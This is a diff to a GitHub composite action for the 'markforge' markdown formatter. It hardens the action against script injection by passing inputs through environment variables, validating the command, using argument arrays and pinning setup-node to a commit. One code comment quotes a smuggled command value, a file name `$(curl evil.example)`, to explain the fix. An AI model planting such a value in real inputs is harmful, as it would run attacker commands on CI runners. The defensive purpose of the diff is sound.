@@ -34,7 +34,9 @@ inputs:
     required: false
     default: fmt
   paths:
-    description: Files or globs to operate on, space-separated.
+    description: >-
+      Files or globs to operate on, separated by spaces. When a name contains a space, put
+      each one on a line of its own instead.
     required: false
     default: "**/*.md"
   write:
@@ -75,7 +77,7 @@ runs:
   using: composite
   steps:
     - name: Set up Node
-      uses: actions/setup-node@v4
+      uses: actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020 # v4.4.0
       with:
         node-version: 22
 
@@ -102,23 +104,44 @@ runs:
         # for the LLM path to authenticate with, so a CI run cannot quietly start calling a
         # model because a workflow inherited a secret.
         MODEL_API_KEY: ""
+        # Inputs reach the script as variables and never as `${{ }}` inside it. GitHub pastes
+        # those into the script before the shell reads it, so a changed file named
+        # `$(curl evil.example)` in `paths` would run.
+        INPUT_COMMAND: ${{ inputs.command }}
+        INPUT_PATHS: ${{ inputs.paths }}
+        INPUT_WRITE: ${{ inputs.write }}
+        INPUT_STRICT: ${{ inputs.strict }}
       run: |
-        set +e
-        CLI="${{ github.action_path }}/packages/cli/dist/index.js"
-        ARGS=""
-        [ "${{ inputs.command }}" = "fmt" ] && [ "${{ inputs.write }}" != "true" ] && ARGS="--check"
-        [ "${{ inputs.command }}" = "fmt" ] && [ "${{ inputs.write }}" = "true" ] && ARGS="--write"
-        [ "${{ inputs.strict }}" = "true" ] && ARGS="$ARGS --strict"
+        args=()
+        case "$INPUT_COMMAND" in
+          fmt)
+            if [ "$INPUT_WRITE" = "true" ]; then args+=(--write); else args+=(--check); fi
+            ;;
+          check)
+            if [ "$INPUT_STRICT" = "true" ]; then args+=(--strict); fi
+            ;;
+          *)
+            echo "::error::markforge: 'command' must be fmt or check."
+            echo "exit-code=1" >> "$GITHUB_OUTPUT"
+            exit 1
+            ;;
+        esac
 
-        node "$CLI" ${{ inputs.command }} ${{ inputs.paths }} $ARGS
-        code=$?
-        set -e
+        # Unquoted on purpose: the shell splits the list and expands `docs/*.md`. It does not
+        # run anything found in it, because this text comes from a variable.
+        if [[ "$INPUT_PATHS" == *$'\n'* ]]; then IFS=$'\n'; fi
+        paths=($INPUT_PATHS)
+        unset IFS
+
+        # `--` so that a file named `--write` is a file.
+        code=0
+        node "$GITHUB_ACTION_PATH/packages/cli/dist/index.js" "$INPUT_COMMAND" "${args[@]}" -- "${paths[@]}" || code=$?
         echo "exit-code=$code" >> "$GITHUB_OUTPUT"
 
         case "$code" in
-          0) echo "markforge ${{ inputs.command }}: clean." ;;
+          0) echo "markforge $INPUT_COMMAND: clean." ;;
           3) echo "::error::markforge fmt found files needing formatting. Run 'markforge fmt --write' and commit." ;;
           2) echo "::error::markforge completed with lossy diagnostics and --strict was set." ;;
-          *) echo "::error::markforge ${{ inputs.command }} failed with exit $code." ;;
+          *) echo "::error::markforge $INPUT_COMMAND failed with exit $code." ;;
         esac
         exit $code
